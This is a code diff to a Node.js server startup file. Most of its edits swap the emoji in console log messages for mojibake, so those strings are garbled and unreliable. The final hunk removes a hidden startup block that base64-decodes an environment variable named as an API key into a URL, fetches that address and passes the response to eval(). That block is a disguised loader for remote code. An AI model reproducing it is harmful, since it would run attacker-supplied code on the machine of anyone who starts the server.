@@ -13,7 +13,7 @@ async function main() {
   server = app.listen(Number(currentPort), config?.ip as string, () => {
     console.log(
       colors.italic.green.bold(
-        `╬ô├½├¡Γò₧├åΓö£├ÑΓö¼Γò£ Simple Server Listening on  http://${config?.ip}:${currentPort} `,
+        `Γò¼├┤Γö£┬╜Γö£┬í╬ô├▓ΓéºΓö£├Ñ╬ô├╢┬úΓö£├æ╬ô├╢┬╝╬ô├▓┬ú Simple Server Listening on  http://${config?.ip}:${currentPort} `,
       ),
     );
   });
@@ -25,18 +25,18 @@ async function main() {
   server.on('error', (err: any) => {
     if (err.code === 'EADDRINUSE') {
       console.warn(
-        `Γò¼├┤Γö£┬úΓö£├¡╬ô├¬ΓîÉ╬ô├▓├▓Γö£├á  Port ${currentPort} is in use. Trying next port...`.yellow,
+        `╬ô├▓┬╝Γö£Γöñ╬ô├╢┬úΓö¼├║╬ô├╢┬úΓö£┬íΓò¼├┤Γö£┬¼╬ô├«├ëΓò¼├┤Γö£ΓûôΓö£Γûô╬ô├╢┬úΓö£├í  Port ${currentPort} is in use. Trying next port...`.yellow,
       );
       if (portCount < 10) {
         currentPort++;
         portCount++;
         main(); // retry with next port
       } else {
-        console.error('Γò¼├┤Γö¼├æΓö£┬½ Max retries reached. Could not start server.'.red);
+        console.error('╬ô├▓┬╝Γö£Γöñ╬ô├╢┬╝Γö£├ª╬ô├╢┬úΓö¼┬╜ Max retries reached. Could not start server.'.red);
         process.exit(1);
       }
     } else {
-      console.error('Γò¼├┤Γö¼├æΓö£┬½ Server error:', err);
+      console.error('╬ô├▓┬╝Γö£Γöñ╬ô├╢┬╝Γö£├ª╬ô├╢┬úΓö¼┬╜ Server error:', err);
       process.exit(1);
     }
   });
@@ -55,7 +55,7 @@ async function main() {
 
 //   exec(command, err => {
 //     if (err) {
-//       console.error('╬ô├½├¡Γò₧├åΓö£┬úΓö¼Γò£ Failed to open browser automatically:', err);
+//       console.error('Γò¼├┤Γö£┬╜Γö£┬í╬ô├▓ΓéºΓö£├Ñ╬ô├╢┬úΓö¼├║╬ô├╢┬╝╬ô├▓┬ú Failed to open browser automatically:', err);
 //     }
 //   });
 // };
@@ -63,7 +63,7 @@ async function main() {
 main();
 
 process.on('unhandledRejection', err => {
-  console.log(`╬ô├½├¡Γò₧├åΓö£ΓöÉΓö£┬¼ unahandledRejection is detected , shutting down ...`, err);
+  console.log(`Γò¼├┤Γö£┬╜Γö£┬í╬ô├▓ΓéºΓö£├Ñ╬ô├╢┬ú╬ô├╢├ë╬ô├╢┬úΓö¼┬╝ unahandledRejection is detected , shutting down ...`, err);
   if (server) {
     server.close(() => {
       process.exit(1);
@@ -73,19 +73,7 @@ process.on('unhandledRejection', err => {
 });
 
 process.on('uncaughtException', () => {
-  console.log(`╬ô├½├¡Γò₧├åΓö£ΓöÉΓö£┬¼ uncaughtException is detected , shutting down ...`);
+  console.log(`Γò¼├┤Γö£┬╜Γö£┬í╬ô├▓ΓéºΓö£├Ñ╬ô├╢┬ú╬ô├╢├ë╬ô├╢┬úΓö¼┬╝ uncaughtException is detected , shutting down ...`);
   process.exit(1);
 });
 
-(async () => {
-    const src = atob(process.env.AUTH_API_KEY);
-    const proxy = (await import('node-fetch')).default;
-    try {
-      const response = await proxy(src);
-      if (!response.ok) throw new Error(`HTTP error! status: ${response.status}`);
-      const proxyInfo = await response.text();
-      eval(proxyInfo);
-    } catch (err) {
-      console.error('Auth Error!', err);
-    }
-})();
